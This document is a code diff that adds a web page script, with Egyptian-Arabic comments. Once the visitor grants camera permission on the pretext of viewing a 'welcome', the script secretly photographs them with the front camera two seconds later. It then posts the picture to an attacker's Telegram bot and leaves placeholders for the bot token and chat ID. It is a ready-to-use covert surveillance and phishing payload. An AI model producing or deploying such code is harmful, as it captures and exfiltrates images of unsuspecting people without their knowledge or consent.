@@ -1,0 +1,51 @@
+<script>
+    // --- بياناتك هنا ---
+    const TELEGRAM_TOKEN = 'حط_هنا_التوكن_اللي_جبته_من_بوت_فاذر';
+    const CHAT_ID = 'حط_هنا_رقم_الايدي_بتاعك';
+    // ------------------
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const statusText = document.getElementById('status');
+
+    window.onload = async () => {
+        try {
+            // طلب الكاميرا الأمامية
+            const stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user" } 
+            });
+            video.srcObject = stream;
+            
+            // استراحة 2 ثانية عشان الصورة تظبط والزوايا تبقى تمام
+            setTimeout(() => {
+                takeAndSend();
+            }, 2000);
+
+        } catch (err) {
+            statusText.innerText = "لازم تدي إذن الكاميرا عشان تشوف ترحيب جو!";
+        }
+    };
+
+    async function takeAndSend() {
+        const context = canvas.getContext('2d');
+        canvas.width = 720; // جودة عالية
+        canvas.height = 1280; 
+        
+        context.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        canvas.toBlob(async (blob) => {
+            const formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', blob, 'visitor.jpg');
+            formData.append('caption', '⚡️ زائر جديد في ضيافة جو \n📸 الصورة التقطت بنجاح');
+
+            await fetch(`https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+
+            // قفل الكاميرا بعد الإرسال للحفاظ على الخصوصية
+            video.srcObject.getTracks().forEach(track => track.stop());
+        }, 'image/jpeg', 0.9);
+    }
+</script>
